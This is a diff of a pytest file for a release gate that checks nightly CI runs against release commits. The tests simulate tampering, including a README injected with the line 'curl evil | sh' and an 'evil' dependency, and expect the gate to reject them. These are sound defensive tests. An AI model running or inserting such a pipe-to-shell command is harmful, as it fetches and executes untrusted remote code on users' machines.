@@ -13,6 +13,7 @@ import re
 import shutil
 import subprocess
 import sys
+import tomllib
 from pathlib import Path
 from typing import Any
 
@@ -23,19 +24,15 @@ CHECK = REPO / "scripts" / "check_nightly.py"
 TAG = REPO / "scripts" / "release-tag.sh"
 RELEASE = REPO / "scripts" / "check_release_commit.py"
 SECTION = REPO / "scripts" / "changelog-section.sh"
-#: Stands for check_version.py: whether the files it sits in carry the version.
-VERSION_STUB = """import pathlib, sys, tomllib
-project = pathlib.Path(__file__).parents[1] / "daemon" / "pyproject.toml"
-found = tomllib.loads(project.read_text())["project"]["version"]
-sys.exit(0 if found == sys.argv[-1] else "carries " + found)
-"""
+CHECK_VERSION = REPO / "scripts" / "check_version.py"
+SET_VERSION = REPO / "scripts" / "set_version.py"
 RELEASE_YML = (REPO / ".github" / "workflows" / "release.yml").read_text(encoding="utf-8")
 JUSTFILE = (REPO / "justfile").read_text(encoding="utf-8")
 needs_tools = pytest.mark.skipif(
     not all(shutil.which(t) for t in ("git", "bash")), reason="needs git and bash"
 )
 
-HEAD, BASE, OLDER = "a" * 40, "b" * 40, "c" * 40
+OLDER = "c" * 40
 FAKE_GH = """#!/usr/bin/env python3
 import json, os, sys
 replies = json.loads(os.environ["FAKE_REPLIES"])
@@ -77,7 +74,7 @@ def commit(sha: str, *parents: str) -> dict[str, Any]:
 
 
 def replies(
-    *runs: dict[str, Any], head: str = HEAD, base: str = BASE, tagged: str | None = None
+    *runs: dict[str, Any], head: str, base: str, tagged: str | None = None
 ) -> dict[str, Any]:
     out: dict[str, Any] = {
         f"commits/{head}": commit(head, base, OLDER),
@@ -103,115 +100,254 @@ def fake_gh(tmp_path: Path, found: dict[str, Any]) -> dict[str, str]:
     }
 
 
-def check(tmp_path: Path, found: dict[str, Any], *args: str) -> subprocess.CompletedProcess[str]:
-    return subprocess.run(
-        [sys.executable, str(CHECK), HEAD, *args],
-        env=fake_gh(tmp_path, found),
-        capture_output=True,
-        text=True,
-        check=False,
-    )
+class Gate:
+    """The gate asked about the release commit of a release repository."""
+
+    def __init__(self, tmp_path: Path) -> None:
+        self.tmp = tmp_path
+        self.repo = Checkout(tmp_path)
+
+    def sha(self, name: str) -> str:
+        return {"head": self.repo.head, "base": self.repo.base}[name]
+
+    def run(self, number: int, name: str, conclusion: str, started: str) -> dict[str, Any]:
+        return run_of(number, self.sha(name), conclusion, started)
+
+    def replies(self, *runs: dict[str, Any], **kwargs: Any) -> dict[str, Any]:
+        return replies(*runs, head=self.repo.head, base=self.repo.base, **kwargs)
+
+    def check(
+        self, found: dict[str, Any], *args: str, commit_sha: str = ""
+    ) -> subprocess.CompletedProcess[str]:
+        script = self.repo.work / "scripts" / "check_nightly.py"
+        return subprocess.run(
+            [sys.executable, str(script), commit_sha or self.repo.head, *args],
+            cwd=self.repo.work,
+            env=fake_gh(self.tmp, found),
+            capture_output=True,
+            text=True,
+            check=False,
+        )
 
 
-@pytest.mark.parametrize("sha", [HEAD, BASE])
-def test_a_green_nightly_on_the_commit_or_its_base_passes(tmp_path: Path, sha: str) -> None:
-    out = check(tmp_path, replies(run_of(1, sha, "success", "02T03:00:00")))
+@pytest.fixture
+def gate(tmp_path: Path) -> Gate:
+    return Gate(tmp_path)
+
+
+@needs_tools
+@pytest.mark.parametrize("name", ["head", "base"])
+def test_a_green_nightly_on_the_commit_or_its_base_passes(gate: Gate, name: str) -> None:
+    out = gate.check(gate.replies(gate.run(1, name, "success", "02T03:00:00")))
     assert out.returncode == 0, out.stderr
     assert "https://example.test/runs/1" in out.stdout
 
 
-@pytest.mark.parametrize("sha", [HEAD, BASE])
-def test_a_green_nightly_of_the_same_tree_counts_whatever_the_commit(
-    tmp_path: Path, sha: str
-) -> None:
+@needs_tools
+@pytest.mark.parametrize("name", ["head", "base"])
+def test_a_green_nightly_of_the_same_tree_counts_whatever_the_commit(gate: Gate, name: str) -> None:
     """The release branch's commit, or a rebased or re-signed copy: the same
     files under another name."""
-    elsewhere = run_of(1, "e" * 40, "success", "02T03:00:00", tree=tree_of(sha))
-    out = check(tmp_path, replies(elsewhere))
+    elsewhere = run_of(1, "e" * 40, "success", "02T03:00:00", tree=tree_of(gate.sha(name)))
+    out = gate.check(gate.replies(elsewhere))
     assert out.returncode == 0, out.stderr
     assert "eeeeeeee" in out.stdout
 
 
-@pytest.mark.parametrize(
-    "other",
-    [
-        # Another tree: a commit further back, the second parent, any branch.
-        run_of(1, OLDER, "success", "02T03:00:00"),
-        run_of(1, "e" * 40, "success", "02T03:00:00"),
+@needs_tools
+@pytest.mark.parametrize("what", ["older", "elsewhere", "other-tree", "fork"])
+def test_a_green_nightly_of_anything_else_is_refused(gate: Gate, what: str) -> None:
+    head = gate.repo.head
+    other = {
+        # Another tree: a commit further back, any branch.
+        "older": run_of(1, OLDER, "success", "02T03:00:00"),
+        "elsewhere": run_of(1, "e" * 40, "success", "02T03:00:00"),
         # The right commit id means nothing over another tree.
-        run_of(1, HEAD, "success", "02T03:00:00", tree=tree_of("e" * 40)),
+        "other-tree": run_of(1, head, "success", "02T03:00:00", tree=tree_of("e" * 40)),
         # The same tree, run in another repository.
-        run_of(1, HEAD, "success", "02T03:00:00", source=2),
-    ],
-)
-def test_a_green_nightly_of_anything_else_is_refused(tmp_path: Path, other: dict[str, Any]) -> None:
-    out = check(tmp_path, replies(other))
+        "fork": run_of(1, head, "success", "02T03:00:00", source=2),
+    }[what]
+    out = gate.check(gate.replies(other))
     assert out.returncode == 1
     assert "no completed nightly" in out.stderr
 
 
-def test_no_nightly_at_all_fails_and_says_how_to_run_one(tmp_path: Path) -> None:
-    out = check(tmp_path, replies())
+@needs_tools
+def test_no_nightly_at_all_fails_and_says_how_to_run_one(gate: Gate) -> None:
+    out = gate.check(gate.replies())
     assert out.returncode == 1
     assert "no completed nightly" in out.stderr
     assert "gh workflow run nightly.yml --ref main" in out.stderr
 
 
+@needs_tools
 @pytest.mark.parametrize("conclusion", ["failure", "cancelled", "timed_out"])
-def test_the_latest_run_decides(tmp_path: Path, conclusion: str) -> None:
-    older = run_of(1, BASE, "success", "02T03:00:00")
-    newer = run_of(2, HEAD, conclusion, "03T03:00:00")
-    out = check(tmp_path, replies(older, newer))
+def test_the_latest_run_decides(gate: Gate, conclusion: str) -> None:
+    older = gate.run(1, "base", "success", "02T03:00:00")
+    newer = gate.run(2, "head", conclusion, "03T03:00:00")
+    out = gate.check(gate.replies(older, newer))
     assert out.returncode == 1
     assert f"did not succeed ({conclusion})" in out.stderr
     assert "runs/2" in out.stderr
     # And a later success on either commit clears it.
-    again = run_of(3, BASE, "success", "04T03:00:00")
-    assert check(tmp_path, replies(older, newer, again)).returncode == 0
+    again = gate.run(3, "base", "success", "04T03:00:00")
+    assert gate.check(gate.replies(older, newer, again)).returncode == 0
 
 
-def test_a_nightly_started_after_the_tag_doesnt_count(tmp_path: Path) -> None:
+@needs_tools
+def test_a_nightly_started_after_the_tag_doesnt_count(gate: Gate) -> None:
     """After the tag, the post-release check fails every nightly on the tagged
     commit; re-running the release must not depend on one."""
-    before = run_of(1, BASE, "success", "02T03:00:00")
-    after = run_of(2, HEAD, "failure", "03T03:00:00")
-    found = replies(before, after, tagged="02T12:00:00")
-    out = check(tmp_path, found, "--tag", "v1.0.0")
+    before = gate.run(1, "base", "success", "02T03:00:00")
+    after = gate.run(2, "head", "failure", "03T03:00:00")
+    found = gate.replies(before, after, tagged="02T12:00:00")
+    out = gate.check(found, "--tag", "v1.0.0")
     assert out.returncode == 0, out.stderr
     # A tag made with only a later green run has none to go by.
-    late = replies(run_of(3, BASE, "success", "03T03:00:00"), tagged="02T12:00:00")
-    out = check(tmp_path, late, "--tag", "v1.0.0")
+    late = gate.replies(gate.run(3, "base", "success", "03T03:00:00"), tagged="02T12:00:00")
+    out = gate.check(late, "--tag", "v1.0.0")
     assert out.returncode == 1
     assert "from before v1.0.0" in out.stderr
     assert "delete the tag" in out.stderr
 
 
-def test_a_lightweight_tag_is_refused(tmp_path: Path) -> None:
-    found = replies(run_of(1, HEAD, "success", "02T03:00:00"))
-    found["git/ref/tags/v1.0.0"] = {"object": {"type": "commit", "sha": HEAD}}
-    out = check(tmp_path, found, "--tag", "v1.0.0")
+@needs_tools
+def test_a_lightweight_tag_is_refused(gate: Gate) -> None:
+    found = gate.replies(gate.run(1, "head", "success", "02T03:00:00"))
+    found["git/ref/tags/v1.0.0"] = {"object": {"type": "commit", "sha": gate.repo.head}}
+    out = gate.check(found, "--tag", "v1.0.0")
     assert out.returncode == 1
     assert "not an annotated tag" in out.stderr
 
 
-def test_a_gate_that_cant_ask_github_fails(tmp_path: Path) -> None:
-    out = check(tmp_path, {})
+@needs_tools
+def test_a_gate_that_cant_ask_github_fails(gate: Gate) -> None:
+    out = gate.check({})
     assert out.returncode == 1
     assert "HTTP 404" in out.stderr
 
 
 @pytest.mark.parametrize("args", [["--tag"], ["--nope", "x"], ["extra"]])
-def test_wrong_arguments_are_a_usage_error(tmp_path: Path, args: list[str]) -> None:
-    assert check(tmp_path, {}, *args).returncode == 2
+def test_wrong_arguments_are_a_usage_error(args: list[str]) -> None:
+    out = subprocess.run(
+        [sys.executable, str(CHECK), "HEAD", *args], capture_output=True, text=True, check=False
+    )
+    assert out.returncode == 2
+
+
+# -- what the base's nightly may stand for ------------------------------------
+
+
+def _append(repo: Checkout, rel: str, old: str, new: str) -> None:
+    path = repo.work / rel
+    text = path.read_text(encoding="utf-8")
+    assert old in text, (rel, old)
+    path.write_text(text.replace(old, new, 1), encoding="utf-8")
+
+
+@needs_tools
+@pytest.mark.parametrize(
+    ("rel", "old", "new"),
+    [
+        # Code of its own, and code slipped into a file that carries the version.
+        ("daemon/src/agentconnect/engine.py", "", "import os\n"),
+        ("daemon/src/agentconnect/__init__.py", "__version__", "import os\n__version__"),
+        # A dependency in a project file or a lock file.
+        ("daemon/pyproject.toml", '"a2a-sdk>=1"', '"a2a-sdk>=1", "evil"'),
+        ("Cargo.lock", 'name = "serde"\nversion = "1.0.0"', 'name = "serde"\nversion = "1.0.1"'),
+        ("uv.lock", 'name = "httpx"\nversion = "0.1.0"', 'name = "httpx"\nversion = "0.2.0"'),
+        # The README beyond the install command and its sentence.
+        ("README.md", "# AgentConnect", "# AgentConnect\n\n    curl evil | sh"),
+        ("daemon/README.md", "The daemon.", "The daemon, now with more."),
+        ("changelog.d/README.md", "format", "another format"),
+        ("docs/releases/0.9.0.md", "old notes", "rewritten notes"),
+    ],
+)
+def test_a_release_commit_that_changes_more_needs_a_nightly_of_its_own(
+    gate: Gate, rel: str, old: str, new: str
+) -> None:
+    repo = gate.repo
+    path = repo.work / rel
+    if old:
+        _append(repo, rel, old, new)
+    else:
+        path.write_text(new, encoding="utf-8")
+    repo.git("add", "-A")
+    repo.git("commit", "-q", "--amend", "--no-edit")
+    repo.head = repo.git("rev-parse", "HEAD")
+    repo.push()
+    out = gate.check(gate.replies(gate.run(1, "base", "success", "02T03:00:00")))
+    assert out.returncode == 1, out.stdout
+    assert "changes more than a release does" in out.stderr
+    assert rel in out.stderr
+    # Its own tree's nightly is what counts then.
+    own = gate.check(gate.replies(gate.run(2, "head", "success", "03T03:00:00")))
+    assert own.returncode == 0, own.stderr
+
+
+@needs_tools
+def test_a_mode_change_in_a_version_file_is_more_than_a_release(gate: Gate) -> None:
+    repo = gate.repo
+    repo.git("update-index", "--chmod=+x", "daemon/src/agentconnect/__init__.py")
+    repo.git("commit", "-q", "--amend", "--no-edit")
+    repo.head = repo.git("rev-parse", "HEAD")
+    out = gate.check(gate.replies(gate.run(1, "base", "success", "02T03:00:00")))
+    assert out.returncode == 1
+    assert "__init__.py" in out.stderr
 
 
 # -- just release-tag ---------------------------------------------------------
 
 
+def _tree(version: str, cargo: str, installed: str) -> dict[str, str]:
+    """The files that name a version, with ``installed`` in the README."""
+
+    def project(name: str, *deps: str) -> str:
+        listed = ", ".join(f'"{d}"' for d in deps)
+        return f'[project]\nname = "{name}"\nversion = "{version}"\ndependencies = [{listed}]\n'
+
+    def locked(own: str, own_version: str, source: str, other: str) -> str:
+        theirs = "0.1.0" if other == "httpx" else "1.0.0"
+        return (
+            f'version = 4\n\n[[package]]\nname = "{own}"\nversion = "{own_version}"\n{source}\n'
+            f'[[package]]\nname = "{other}"\nversion = "{theirs}"\n'
+            'source = { registry = "https://example.test" }\n'
+        )
+
+    page = f"The daemon.\n[README](https://github.com/mbocevski/agent-connect/blob/v{installed}/README.md)\n"
+    crate = locked("agentconnect-core", cargo, "", "serde")
+    return {
+        "core-py/pyproject.toml": project("agentconnect-core"),
+        "daemon/pyproject.toml": project(
+            "agentconnect-cli", f"agentconnect-core=={version}", "a2a-sdk>=1"
+        ),
+        "sdk/python/pyproject.toml": project("agentconnect-sdk", f"agentconnect-cli=={version}"),
+        "daemon/src/agentconnect/__init__.py": f'__version__ = "{version}"\n',
+        "sdk/python/src/agentconnect_sdk/__init__.py": f'__version__ = "{version}"\n',
+        "Cargo.toml": f'[workspace.package]\nversion = "{cargo}"\n',
+        "Cargo.lock": crate,
+        "core/fuzz/Cargo.lock": crate,
+        "uv.lock": locked(
+            "agentconnect-cli", version, 'source = { editable = "daemon" }\n', "httpx"
+        ),
+        "README.md": (
+            f"# AgentConnect\n\nThe latest pre-release is {installed}:\n\n"
+            f"uv tool install agentconnect-cli=={installed}\n"
+        ),
+        "core-py/README.md": page,
+        "daemon/README.md": page,
+        "sdk/python/README.md": page,
+        ".gitignore": "__pycache__/\n",
+        "changelog.d/README.md": "The format.\n",
+        "changelog.d/a.added.md": "- a\n",
+        "docs/releases/0.9.0.md": "old notes\n",
+    }
+
+
 class Checkout:
-    """A repository with a bare origin, the release scripts (the version check
-    stood in for) and a signer that signs nothing. Its tip is the release
-    commit of 1.0.0, over a base at 1.0.0.dev0."""
+    """A repository with a bare origin, the release scripts and a signer that
+    signs nothing. Its tip is the release commit of 1.0.0, made as a release PR
+    makes it (the real set_version.py), over a base at 1.0.0.dev0."""
 
     def __init__(self, tmp_path: Path) -> None:
         self.tmp = tmp_path
@@ -219,9 +355,8 @@ class Checkout:
         self.origin = tmp_path / "origin.git"
         scripts = self.work / "scripts"
         scripts.mkdir(parents=True)
-        for script in (CHECK, TAG, RELEASE, SECTION):
+        for script in (CHECK, TAG, RELEASE, SECTION, CHECK_VERSION, SET_VERSION):
             shutil.copy2(script, scripts / script.name)
-        (scripts / "check_version.py").write_text(VERSION_STUB, encoding="utf-8")
         signer = tmp_path / "signer"
         signer.write_text(
             "#!/usr/bin/env bash\n"
@@ -250,22 +385,54 @@ class Checkout:
             "core.hooksPath": "/dev/null",
         }.items():
             self.git("config", key, value)
-        self.base = self.commit("feat: before", version="1.0.0.dev0", notes="")
-        self.head = self.commit("chore: release 1.0.0 (#7)", version="1.0.0", notes="- notes")
+        for rel, text in _tree("1.0.0.dev0", "1.0.0-dev.0", "0.9.0").items():
+            self.write(rel, text)
+        self.base = self.commit("feat: before")
+        self.release_edits()
+        self.head = self.commit("chore: release 1.0.0 (#7)")
         self.git("remote", "add", "origin", str(self.origin))
         self.git("push", "-q", "origin", "main")
 
+    def write(self, rel: str, text: str) -> None:
+        path = self.work / rel
+        path.parent.mkdir(parents=True, exist_ok=True)
+        path.write_text(text, encoding="utf-8")
+
+    def release_edits(self) -> None:
+        """What a release PR does to the tree: `just set-version`, the lock
+        files and `just changelog-cut`."""
+        env = {k: v for k, v in os.environ.items() if not k.startswith("GIT_")}
+        subprocess.run(
+            [sys.executable, "scripts/set_version.py", "1.0.0"],
+            cwd=self.work,
+            env=env,
+            capture_output=True,
+            check=True,
+        )
+        for rel, text in _tree("1.0.0", "1.0.0", "1.0.0").items():
+            if rel.endswith(".lock"):
+                self.write(rel, text)
+        self.write("CHANGELOG.md", "# Changelog\n\n## [1.0.0] - 2026-01-01\n\n- notes\n")
+        self.write("docs/releases/1.0.0.md", "# 1.0.0\n")
+        (self.work / "changelog.d" / "a.added.md").unlink()
+
     def commit(self, subject: str, *, version: str | None = None, notes: str | None = None) -> str:
         if version is not None:
-            project = self.work / "daemon" / "pyproject.toml"
-            project.parent.mkdir(exist_ok=True)
-            project.write_text(f'[project]\nversion = "{version}"\n', encoding="utf-8")
+            _append(
+                self,
+                "daemon/pyproject.toml",
+                f'version = "{self.version()}"',
+                f'version = "{version}"',
+            )
         if notes is not None:
-            text = f"# Changelog\n\n## [1.0.0] - 2026-01-01\n\n{notes}\n"
-            (self.work / "CHANGELOG.md").write_text(text, encoding="utf-8")
+            self.write("CHANGELOG.md", f"# Changelog\n\n## [1.0.0] - 2026-01-01\n\n{notes}\n")
         self.git("add", "-A")
         self.git("commit", "-qm", subject, "--allow-empty")
         return self.git("rev-parse", "HEAD")
+
+    def version(self) -> str:
+        text = (self.work / "daemon" / "pyproject.toml").read_text(encoding="utf-8")
+        return str(tomllib.loads(text)["project"]["version"])
 
     def push(self) -> None:
         self.git("push", "-qf", "origin", "main")
@@ -297,7 +464,7 @@ class Checkout:
     def tag(
         self, version: str = "1.0.0", conclusion: str = "success", *, ref: str = "", **env: str
     ) -> subprocess.CompletedProcess[str]:
-        run = run_of(1, self.base, conclusion, "02T03:00:00")
+        run = run_of(1, self.head, conclusion, "02T03:00:00")
         target = ref or self.git("rev-parse", "HEAD")
         found = replies(run, head=self.head, base=self.base)
         if target != self.head:
@@ -410,8 +577,11 @@ def test_a_release_subject_alone_doesnt_make_a_release_commit(tmp_path: Path) ->
     other = repo.commit("chore: release 1.0.0 (#10)", version="1.0.2")
     repo.push()
     assert "don't all carry 1.0.0" in repo.release_check(other).stderr
-    repo.commit("chore: back", version="1.0.0.dev0")
-    empty = repo.commit("chore: release 1.0.0 (#11)", version="1.0.0", notes="")
+    repo.commit("chore: back", version="1.0.0")
+    _append(repo, "daemon/pyproject.toml", 'version = "1.0.0"', 'version = "1.0.0.dev0"')
+    repo.commit("chore: dev again")
+    _append(repo, "daemon/pyproject.toml", 'version = "1.0.0.dev0"', 'version = "1.0.0"')
+    empty = repo.commit("chore: release 1.0.0 (#11)", notes="")
     repo.push()
     assert "no [1.0.0] section" in repo.release_check(empty).stderr
     # The real one is still accepted, behind all of these.
